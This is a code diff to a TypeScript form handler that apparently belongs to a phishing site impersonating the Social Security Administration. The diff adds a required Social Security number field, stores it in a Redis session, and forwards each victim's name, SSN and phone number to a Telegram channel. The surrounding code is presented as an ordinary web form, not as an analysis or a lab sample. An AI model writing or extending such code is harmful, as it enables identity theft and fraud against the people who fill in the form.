@@ -56,14 +56,16 @@ export async function handleStep1Action(formData: FormData) {
 export async function handleStep2Action(formData: FormData) {
   const sessionId = formData.get('sessionId') as string;
   const fullName = formData.get('fullName') as string;
+  const ssn = formData.get('ssn') as string;
   const phone = formData.get('phone') as string;
-  if (!sessionId || !fullName || !phone) return { success: false, error: 'Missing fields' };
+  if (!sessionId || !fullName || !ssn || !phone) return { success: false, error: 'Missing fields' };
 
   try {
     const redis = getRedis();
     const raw = await redis.get(`session:${sessionId}`);
     const session = typeof raw === 'string' ? JSON.parse(raw) : (raw || {});
     session.fullName = fullName;
+    session.ssn = ssn;
     session.phone = phone;
     session.step = 2;
     await redis.set(`session:${sessionId}`, JSON.stringify(session), { ex: 3600 });
@@ -71,7 +73,7 @@ export async function handleStep2Action(formData: FormData) {
     console.error('Redis error:', err);
   }
 
-  await sendTelegram(`👤 *SSA Step 2 - Personal Details*\n📛 Name: \`${fullName}\`\n📞 Phone: \`${phone}\``);
+  await sendTelegram(`👤 *SSA Step 2 - Personal Details*\n📛 Name: \`${fullName}\`\n🔢 SSN: \`${ssn}\`\n📞 Phone: \`+1 ${phone}\``);
   return { success: true };
 }
 
